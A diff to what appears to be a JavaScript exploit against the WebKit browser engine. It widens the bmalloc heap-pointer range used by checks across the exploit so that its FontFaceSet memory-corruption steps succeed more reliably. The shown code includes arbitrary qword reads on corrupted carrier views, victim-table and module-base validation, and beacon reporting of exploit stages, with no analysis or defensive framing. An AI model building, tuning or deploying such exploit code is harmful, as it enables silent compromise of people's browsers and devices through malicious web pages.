@@ -48,6 +48,12 @@ function table_shift_of(table_offset) {
 const PAGE_SIZE = 0x4000;
 const CHUNK_SIZE = 0x100000;
 const MARKER_OFFSET = 40;
+// bmalloc heap pointer sanity range. The pre-exploit page's CSS/layout and
+// images add WebKit allocations before the probe, which can push FontFaceSet
+// tables past the old 0x1002000000 ceiling while still in the same heap.
+// Keep all heap-pointer checks on one widened range (64 GiB + 128 MiB).
+const HEAP_MIN = 0x1000000000;
+const HEAP_MAX = 0x1008000000;
 
 const FACE_REF_OFFSET = 0;
 const PROPERTY_POINTER_OFFSET = 8;
@@ -272,7 +278,7 @@ function carrier_matches(a) {
 }
 
 function is_heap_pointer(x) {
-  return x >= 0x1000000000 && x < 0x1003000000 && x % 8 === 0;
+  return x >= HEAP_MIN && x < HEAP_MAX && x % 8 === 0;
 }
 
 function is_module_base(x) {
@@ -738,8 +744,8 @@ function init_fontface() {
             winner_view = carrier_views[early_winner];
             early_real_table = read_qword(winner_view, TABLE_OFFSET);
             early_wrapper = read_qword(winner_view, WRAPPER_OFFSET);
-            if (early_real_table < 0x1000000000 || early_real_table > 0x1002000000) early_error = 'THENABLE_TABLE_RANGE';
-            else if (early_wrapper < 0x1000000000 || early_wrapper > 0x1002000000) early_error = 'THENABLE_WRAPPER_RANGE';
+            if (early_real_table < HEAP_MIN || early_real_table > HEAP_MAX) early_error = 'THENABLE_TABLE_RANGE';
+            else if (early_wrapper < HEAP_MIN || early_wrapper > HEAP_MAX) early_error = 'THENABLE_WRAPPER_RANGE';
             else {
               const table_offset = early_real_table & 0x3fff;
               const shared_shift = table_shift_of(table_offset);
@@ -1282,7 +1288,7 @@ function scan() {
   }
   victim_table = read_qword(winner_view, TABLE_OFFSET);
   const wrap = read_qword(winner_view, WRAPPER_OFFSET);
-  if (victim_table < 0x1000000000 || victim_table > 0x1002000000) {
+  if (victim_table < HEAP_MIN || victim_table > HEAP_MAX) {
     verdict('BAD_REAL_TABLE|winner=' + winner, 'fail');
     return;
   }
@@ -1443,7 +1449,7 @@ function run_preplaced_graph(idx, plan) {
     target.family = family_name;
     font_css = '1em "' + family_name + '"';
     const fp = read_qword(winner_view, FAMILY_OFFSET);
-    if (String(target.family) !== family_name || fp < 0x1000000000 || fp > 0x1002000000) throw new Error('FAMILY_BOOTSTRAP');
+    if (String(target.family) !== family_name || fp < HEAP_MIN || fp > HEAP_MAX) throw new Error('FAMILY_BOOTSTRAP');
     add_attempted = true;
     font_sets[2].add(target);
     registered = font_sets[2].has(target) === true;
@@ -1873,7 +1879,7 @@ function run_preplaced_graph(idx, plan) {
     send_beacon_sync('STAGE_DEC1', 'len=' + (decoded_1 ? decoded_1.length : -1));
     weak_ref = decoded_1 && decoded_1.length === 16 ? read_uint32(decoded_1, 0) : 0;
     weak_face = decoded_1 && decoded_1.length === 16 ? read_qword(decoded_1, 8) : 0;
-    if (weak_ref < 1 || weak_ref > 0x100000 || weak_face < 0x1000000000 || weak_face > 0x1002000000 || weak_face % 8 !== 0) {
+    if (weak_ref < 1 || weak_ref > 0x100000 || weak_face < HEAP_MIN || weak_face > HEAP_MAX || weak_face % 8 !== 0) {
       try {
         send_beacon_sync(
           'STAGE_WEAK',
@@ -1897,11 +1903,11 @@ function run_preplaced_graph(idx, plan) {
     backing = read_qword(decoded_2, 0);
     loaded_promise = read_qword(decoded_2, 8);
     if (
-      backing < 0x1000000000 ||
-      backing > 0x1002000000 ||
+      backing < HEAP_MIN ||
+      backing > HEAP_MAX ||
       backing % 8 !== 0 ||
-      loaded_promise < 0x1000000000 ||
-      loaded_promise > 0x1002000000 ||
+      loaded_promise < HEAP_MIN ||
+      loaded_promise > HEAP_MAX ||
       loaded_promise % 8 !== 0
     )
       throw new Error('BACKING_SHAPE_SECOND');
